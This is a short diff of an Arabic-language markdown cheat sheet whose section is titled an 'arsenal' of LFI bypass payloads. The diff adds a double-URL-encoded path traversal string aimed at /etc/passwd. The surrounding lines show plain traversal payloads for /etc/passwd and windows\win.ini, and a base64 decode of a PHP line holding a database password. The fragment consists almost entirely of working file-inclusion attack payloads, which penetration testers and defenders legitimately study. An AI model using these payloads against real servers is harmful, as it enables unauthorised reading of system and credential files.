@@ -101,6 +101,8 @@ echo "PD9waHAgJGRiX3Bhc3MgPSAiU3VwZXJTZWNyZXQxMjMiOyA/Pg==" | base64 -d
 ## 🛠️ 3. ترسانة حمولات التجاوز الشاملة (LFI Bypass Payloads)
 
 ```
+..%252f..%252f..%252fetc/passwd
+
 # 1. التجاوز الأساسي والعميق
 ../../../../../../../../etc/passwd
 ..\..\..\..\..\..\..\..\windows\win.ini
